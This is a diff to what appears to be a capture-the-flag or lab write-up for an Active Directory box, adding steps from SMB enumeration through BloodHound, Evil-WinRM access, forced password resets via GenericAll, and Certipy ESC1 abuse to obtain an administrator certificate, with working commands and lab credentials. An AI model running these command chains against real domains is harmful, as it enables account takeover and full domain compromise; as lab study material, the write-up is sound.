@@ -119,11 +119,15 @@ got read access on `Human Resources` share
 
 <figure><img src="../../../.gitbook/assets/image (321).png" alt=""><figcaption></figcaption></figure>
 
+***
+
 #### <mark style="color:yellow;">4. File Enumeration</mark>
 
 <figure><img src="../../../.gitbook/assets/image (322).png" alt=""><figcaption></figcaption></figure>
 
 enumerated all the file and i got password prompt for one of the file
+
+***
 
 #### <mark style="color:yellow;">5. Using pdf2john to get hash and crack it</mark>
 
@@ -139,6 +143,8 @@ got another password `Welcome2025!@`
 
 we have 3 passwords in total and 3 username including `hr` and `helpdesk`
 
+***
+
 #### <mark style="color:yellow;">6. Enumerate SMB for more usernames</mark>
 
 ```
@@ -146,6 +152,8 @@ nxc smb 10.1.41.3 -u 'e.hills' -p 'Il0vemyj0b2025!' --users --users-export users
 ```
 
 <figure><img src="../../../.gitbook/assets/image (324).png" alt=""><figcaption></figcaption></figure>
+
+***
 
 #### <mark style="color:yellow;">7. password spray on multiple user and password list</mark>
 
@@ -160,3 +168,95 @@ got 2 hit so we will focus on `a.harris` as `e.hills` was a given creds
 `a.harris`
 
 `Welcome2025!@`
+
+***
+
+#### <mark style="color:yellow;">8. Bloodhound</mark>
+
+```
+bloodhound-python -d WELCOME.LOCAL -dc DC01.WELCOME.LOCAL -u 'e.hills' -p 'Il0vemyj0b2025!' -c All -ns 10.1.41.3 -no-pass --zip -v
+```
+
+<figure><img src="../../../.gitbook/assets/image (326).png" alt=""><figcaption></figcaption></figure>
+
+we can use Evil Win-RM
+
+<figure><img src="../../../.gitbook/assets/image (327).png" alt=""><figcaption></figcaption></figure>
+
+***
+
+### <mark style="color:$success;">Initial access and privilege escalation</mark>
+
+#### <mark style="color:yellow;">1. Evil Win-RM</mark>
+
+```
+evil-winrm -i 10.1.41.3 -u 'a.harris' -p 'Welcome2025!@'
+```
+
+<figure><img src="../../../.gitbook/assets/image (328).png" alt=""><figcaption></figcaption></figure>
+
+***
+
+#### <mark style="color:yellow;">2. Generic All</mark>
+
+as seen in bloodhound we have `generic-all` on `I.PARK` so we will go with `force change password`
+
+```
+net rpc password "I.PARK" 'newP@ssword2023' -U "WELCOME.LOCAL"/'a.harris'%'Welcome2025!@' -S "DC01.WELCOME.LOCAL"
+```
+
+verifying if it worked or not:
+
+<figure><img src="../../../.gitbook/assets/image (329).png" alt=""><figcaption></figcaption></figure>
+
+it worked
+
+***
+
+#### <mark style="color:yellow;">3. Back to bloodhound</mark>
+
+<figure><img src="../../../.gitbook/assets/image (330).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (331).png" alt=""><figcaption></figcaption></figure>
+
+so `I.PARK` -> `SVC_CA` -> then see if there's any vulnerability in certificates&#x20;
+
+***
+
+#### <mark style="color:yellow;">4. force change password</mark>
+
+```
+net rpc password "svc_ca" 'newP@ssword2022' -U "WELCOME.LOCAL"/'I.PARK'%'newP@ssword2023' -S "DC01.WELCOME.LOCAL"
+```
+
+verify
+
+<figure><img src="../../../.gitbook/assets/image (332).png" alt=""><figcaption></figcaption></figure>
+
+***
+
+#### <mark style="color:yellow;">5. Certipy and ESC1</mark>
+
+```
+certipy-ad find -u svc_ca@WELCOME.local -p 'newP@ssword2022' -dc-ip 10.1.41.3 -vulnerable -debug
+```
+
+<figure><img src="../../../.gitbook/assets/image (335).png" alt=""><figcaption></figcaption></figure>
+
+```
+certipy-ad req -u "svc_ca@welcome.local" -p 'newP@ssword2022' -dc-ip "10.1.41.3" -target "DC01.welcome.local" -ca 'WELCOME-CA' -template 'Welcome-Template' -upn 'administrator@welcome.local' -dns 10.1.41.3 -debug
+```
+
+<figure><img src="../../../.gitbook/assets/image (336).png" alt=""><figcaption></figcaption></figure>
+
+```
+certipy-ad auth -pfx administrator_10.pfx -dc-ip 10.1.41.3
+```
+
+<figure><img src="../../../.gitbook/assets/image (337).png" alt=""><figcaption></figcaption></figure>
+
+<figure><img src="../../../.gitbook/assets/image (338).png" alt=""><figcaption></figcaption></figure>
+
+done
+
+<figure><img src="../../../.gitbook/assets/image (339).png" alt=""><figcaption></figcaption></figure>
